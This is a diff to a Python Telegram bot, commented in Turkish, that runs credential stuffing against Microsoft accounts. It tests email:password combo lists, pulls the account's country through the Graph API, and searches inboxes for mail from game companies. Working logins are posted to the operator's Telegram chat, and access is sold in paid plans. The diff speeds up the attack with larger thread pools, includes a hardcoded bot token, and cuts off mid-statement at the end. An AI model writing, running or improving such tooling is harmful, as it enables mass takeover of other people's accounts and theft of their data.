@@ -1,10 +1,9 @@
-import sys, os, re, json, time, random, threading, requests, zipfile, io, configparser
+import sys, os, re, json, time, random, threading, requests, zipfile, io, configparser, concurrent.futures
 from urllib.parse import urlparse, parse_qs
 from datetime import datetime, timedelta
 import urllib3
 from requests.adapters import HTTPAdapter
 from urllib3.util.retry import Retry
-from collections import deque
 
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
@@ -15,7 +14,7 @@ BOT_TOKEN = "9284156695:AAEJdakK06BTNwQ9WsxPBneHe5644GiEREU"
 ADMIN_ID = 7969180514
 ADMIN_USERNAME = "@admin"
 
-ADMIN_THREAD = 10
+ADMIN_THREAD = 5
 KEY_FILE = "keys.json"
 USER_FILE = "users.json"
 ZIP_FILE = "Sonuclar.zip"
@@ -45,9 +44,6 @@ FLAG_MAP = {
 def get_flag(code):
     return FLAG_MAP.get((code or "").upper(), "🏴")
 
-# ============================================================
-# ORİJİNAL KODDAKİ TÜM GAME EMAİLLER
-# ============================================================
 GAME_EMAILS = {
     "supercell": {"email": "noreply@id.supercell.com", "label": "🎮 SUPERCELL"},
     "supercell2": {"email": "no-reply@email.supercell.com", "label": "🎮 SUPERCELL2"},
@@ -69,10 +65,10 @@ GAME_EMAILS = {
 }
 
 PLANS = {
-    "free": {"name": "Free", "daily_limit": 5000, "single_limit": 1500, "duration": None, "thread": 10},
+    "free": {"name": "Free", "daily_limit": 5000, "single_limit": 1500, "duration": None, "thread": 5},
     "daily": {"name": "Daily", "daily_limit": 0, "single_limit": 3000, "duration": 24, "thread": 10},
-    "weekly": {"name": "Weekly", "daily_limit": 0, "single_limit": 5000, "duration": 168, "thread": 10},
-    "monthly": {"name": "Monthly", "daily_limit": 0, "single_limit": 7000, "duration": 720, "thread": 10},
+    "weekly": {"name": "Weekly", "daily_limit": 0, "single_limit": 5000, "duration": 168, "thread": 15},
+    "monthly": {"name": "Monthly", "daily_limit": 0, "single_limit": 7000, "duration": 720, "thread": 20},
     "admin": {"name": "Admin", "daily_limit": 0, "single_limit": 0, "duration": None, "thread": None},
 }
 
@@ -213,7 +209,7 @@ def cokludosyayukle(dosya_listesi):
     return list(dict.fromkeys(tum_hesaplar))
 
 # ============================================================
-# YENİ INBOX CHECKER MOTORU (GRAPH API)
+# MOTOR (GRAPH API)
 # ============================================================
 class MicrosoftInboxChecker:
     def __init__(self, email, password, proxy=None):
@@ -269,7 +265,6 @@ class MicrosoftInboxChecker:
     def get_profile_via_graph(self, token):
         try:
             headers = {'Authorization': f'Bearer {token}'}
-            # User.Read izni ile ülke bilgisini çekiyoruz
             r = self.s.get('https://graph.microsoft.com/v1.0/me', headers=headers, timeout=10, verify=False)
             if r.status_code == 200:
                 data = r.json()
@@ -312,7 +307,6 @@ def tarama_yap(chat_id, accounts, dosya_adi):
 
     state = {"checked": 0, "hit": 0, "bad": 0, "twofa": 0, "errors": 0, "hits": [], "2fa_list": []}
     lock = threading.Lock()
-    semaphore = threading.BoundedSemaphore(thread_sayisi)
 
     sent = requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage", data={"chat_id": chat_id, "text": "⚡️ Tarama Başlıyor..."}, timeout=15).json()
     msg_id = sent["result"]["message_id"] if sent.get("ok") else None
@@ -321,8 +315,8 @@ def tarama_yap(chat_id, accounts, dosya_adi):
         try:
             if tarama_durdur.get(chat_id, False): return
             
-            # Hız sınırlayıcı (Saniyede 5-6 hesap)
-            time.sleep(random.uniform(0.2, 0.5))
+            # İşçi bazlı gecikme (Thread başına)
+            time.sleep(random.uniform(0.1, 0.3))
             
             email, password = combo.split(":", 1)
             proxy_str = get_user_proxy(chat_id)
@@ -334,7 +328,7 @@ def tarama_yap(chat_id, accounts, dosya_adi):
                 if status == "SUCCESS":
                     graph_token = c.get_graph_token()
                     if graph_token:
-                        c.get_profile_via_graph(graph_token) # Ülkeyi çeker
+                        c.get_profile_via_graph(graph_token)
                     
                     hits = c.check_inbox()
                     if hits:
@@ -345,7 +339,10 @@ def tarama_yap(chat_id, accounts, dosya_adi):
                         line = f"{combo} | {flag} {c.country} | {hits_str}"
                         state["hits"].append(line)
                         print(f"[HIT] {line}", flush=True)
-                        bot.send_message(ADMIN_ID, f"🎯 **HIT**\n`{combo}`\n🌐 Country: {flag} {c.country}\n📧 Mails: {hits_str}", parse_mode='Markdown')
+                        
+                        requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage", 
+                                      data={"chat_id": ADMIN_ID, "text": f"🎯 **HIT**\n`{combo}`\n🌐 Country: {flag} {c.country}\n📧 Mails: {hits_str}", "parse_mode": "Markdown"}, 
+                                      timeout=15)
                 elif status == "2FA":
                     state["twofa"] += 1
                     state["2fa_list"].append(combo)
@@ -355,7 +352,6 @@ def tarama_yap(chat_id, accounts, dosya_adi):
             with lock: state["errors"] += 1
         finally:
             with lock: state["checked"] += 1
-            semaphore.release()
 
     def progress_updater():
         while True:
@@ -373,16 +369,13 @@ def tarama_yap(chat_id, accounts, dosya_adi):
 
     threading.Thread(target=progress_updater, daemon=True).start()
 
-    threads = []
-    for combo in accounts:
-        if tarama_durdur.get(chat_id, False): break
-        semaphore.acquire()
-        t = threading.Thread(target=check_one, args=(combo,))
-        t.daemon = True
-        t.start()
-        threads.append(t)
-
-    for t in threads: t.join()
+    with concurrent.futures.ThreadPoolExecutor(max_workers=thread_sayisi) as executor:
+        futures = {executor.submit(check_one, combo) for combo in accounts}
+        for future in concurrent.futures.as_completed(futures):
+            if tarama_durdur.get(chat_id, False):
+                break
+            try: future.result()
+            except: pass
 
     try:
         with zipfile.ZipFile(ZIP_FILE, 'w', zipfile.ZIP_DEFLATED) as zf:
@@ -455,7 +448,14 @@ def key_menu(chat_id):
     send_message(chat_id, "🔑 CREATE KEY", keyboard)
 
 def thread_menu(chat_id):
-    keyboard = {"inline_keyboard": [[{"text": "5", "callback_data": "thread_5"}, {"text": "10", "callback_data": "thread_10"}, {"text": "20", "callback_data": "thread_20"}], [{"text": "🔙 Geri", "callback_data": "main_menu"}]]}
+    keyboard = {
+        "inline_keyboard": [
+            [{"text": "1", "callback_data": "thread_1"}, {"text": "3", "callback_data": "thread_3"}, {"text": "5", "callback_data": "thread_5"}],
+            [{"text": "10", "callback_data": "thread_10"}, {"text": "15", "callback_data": "thread_15"}, {"text": "20", "callback_data": "thread_20"}],
+            [{"text": "30", "callback_data": "thread_30"}, {"text": "50", "callback_data": "thread_50"}],
+            [{"text": "🔙 Geri", "callback_data": "main_menu"}],
+        ]
+    }
     send_message(chat_id, f"⚡ THREAD SETTINGS\n\nCurrent: {ADMIN_THREAD}", keyboard)
 
 # ============================================================
@@ -572,11 +572,4 @@ def telegram_bot():
                                     save_db()
                                 threading.Thread(target=tarama_yap, args=(chat_id, benzersiz, "multi"), daemon=True).start()
                             else: send_message(chat_id, "❌ No valid accounts.")
-                            del multi_bekleyen[chat_id]
-                        else: send_message(chat_id, "❌ Start Multi Scan first.")
-        except Exception as e:
-            print(f"[LOOP] {e}", flush=True)
-            time.sleep(5)
-
-if __name__ == "__main__":
-    telegram_bot()
+                            del multi_bekleyen
